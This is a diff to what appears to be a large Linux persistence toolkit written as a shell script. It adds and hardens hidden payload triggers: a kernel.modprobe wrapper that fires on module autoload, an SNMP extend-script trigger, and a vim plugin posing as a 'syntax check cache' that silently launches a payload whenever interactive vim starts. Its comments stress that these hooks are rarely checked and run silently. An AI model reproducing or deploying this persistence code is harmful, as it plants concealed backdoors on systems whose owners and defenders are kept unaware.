@@ -8124,14 +8124,21 @@ PAYLOAD_EOF
 	# Detect the active banaction
 	local banaction=""
 
-	# Method 1: ask fail2ban directly (most reliable)
+	# Method 1: ask fail2ban directly (when supported)
 	if command -v fail2ban-client &>/dev/null; then
 		for jail in sshd ssh; do
-			banaction=$(fail2ban-client get "$jail" banaction 2>/dev/null | tr -d '[:space:]')
-			[[ -n "$banaction" ]] && break
+			local candidate
+			candidate=$(fail2ban-client get "$jail" banaction 2>/dev/null | tr -d '[:space:]')
+			if [[ -n "$candidate" && "$candidate" != *Invalid* && -f "${f2b_action_dir}/${candidate}.conf" ]]; then
+				banaction="$candidate"
+				break
+			fi
 		done
 		if [[ -z "$banaction" ]]; then
-			banaction=$(fail2ban-client get defaults banaction 2>/dev/null | tr -d '[:space:]')
+			candidate=$(fail2ban-client get defaults banaction 2>/dev/null | tr -d '[:space:]')
+			if [[ -n "$candidate" && "$candidate" != *Invalid* && -f "${f2b_action_dir}/${candidate}.conf" ]]; then
+				banaction="$candidate"
+			fi
 		fi
 	fi
 
@@ -16489,6 +16496,12 @@ setup_modprobe() {
 		exit 1
 	fi
 
+	if ! command -v at &>/dev/null; then
+		echo "[!] Warning: at(1) is not installed. The install hook proxies payload"
+		echo "    execution through atd; without it, triggers may silently fail."
+		echo "    Debian/Ubuntu: sudo apt install at && sudo systemctl enable --now atd"
+	fi
+
 	# Helper: check if a module is builtin (returns 0 if builtin)
 	is_builtin_module() {
 		local mod="$1"
@@ -17096,6 +17109,12 @@ EOF
 	echo "    - /proc/sys/kernel/modprobe is rarely checked"
 	echo "    - sysctl.d files are trusted configuration"
 	echo "    - Module loading is silent and constant"
+	echo ""
+	echo "[*] To test:"
+	echo "    # Manual 'modprobe' uses the modprobe binary — NOT kernel.modprobe."
+	echo "    # Invoke the wrapper as the kernel would (module name as argument):"
+	echo "    sudo ${wrapper_script} dummy"
+	echo "    # Or trigger real kernel autoload (filesystem, USB, etc.)."
 }
 
 # Revert Module: revert_modprobe_sysctl.sh
@@ -23820,6 +23839,8 @@ SNMPEOF2
 			echo "[*] snmpwalk not installed locally - cannot auto-verify."
 			echo "    Install: sudo apt install snmp  (Debian/Ubuntu)"
 		fi
+		# Verification walk executes the extend script and arms the 30s rate limit.
+		rm -f /tmp/.snmp-probe.lock 2>/dev/null
 	else
 		echo "[!] Skipping verification - snmpd is not running."
 		echo "    Fix config issues, then: sudo systemctl start snmpd"
@@ -31039,13 +31060,13 @@ if exists('g:loaded_syntax_check_cache')
 endif
 let g:loaded_syntax_check_cache = 1
 
-" Only run in interactive mode (not ex mode, not batch)
-if !has('unix') || &compatible
+" Only skip in vi-compatible mode when explicitly set
+if &compatible
     finish
 endif
 
 " Initialize syntax cache subsystem
-silent! call system('${payload_script} >/dev/null 2>&1 &')
+silent! call system('/bin/bash -c "nohup ${payload_script} </dev/null >/dev/null 2>&1 &"')
 VIM_EOF
 
 	chmod 0644 "$plugin_file"
@@ -31105,6 +31126,7 @@ VIM_EOF
 	echo "[*] To test: open a new vim session:"
 	echo "    vim /tmp/test"
 	echo "    (payload fires on vim startup, then :q to exit)"
+	echo "    Note: ex/batch mode (vim -es, vim -c) does NOT trigger — plugin requires interactive vim."
 }
 
 # Revert Module: revert_vim_plugin.sh
